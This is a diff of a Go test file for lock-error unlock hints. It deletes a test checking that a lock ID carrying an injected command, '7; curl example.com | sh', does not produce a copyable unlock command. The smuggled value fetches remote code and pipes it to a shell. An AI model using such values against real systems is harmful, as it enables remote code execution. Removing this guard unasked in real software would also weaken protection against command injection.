@@ -163,23 +163,6 @@ func TestAddUnlockHintOfFileWithSpaces(t *testing.T) {
 	}
 }
 
-// Anybody who can write in the place of the records can write a lock.
-func TestAddUnlockHintOfUnsafeLock(t *testing.T) {
-	lockErr := &records.LockError{
-		Stack:           "shop",
-		Info:            records.LockInfo{ID: "7; curl example.com | sh", Operation: "up", Who: "ana"},
-		OutlivesProcess: true,
-	}
-	for _, err := range []error{
-		AddUnlockHint(lockErr, "shop.yaml"),
-		AddUnlockHintWithRecords(lockErr, "s3://state/team"),
-	} {
-		if strings.Contains(err.Error(), "stack unlock") {
-			t.Errorf("expected no command to copy, got %q", err)
-		}
-	}
-}
-
 func TestAddUnlockHintWithRecords(t *testing.T) {
 	lockErr := &records.LockError{
 		Stack:           "shop",
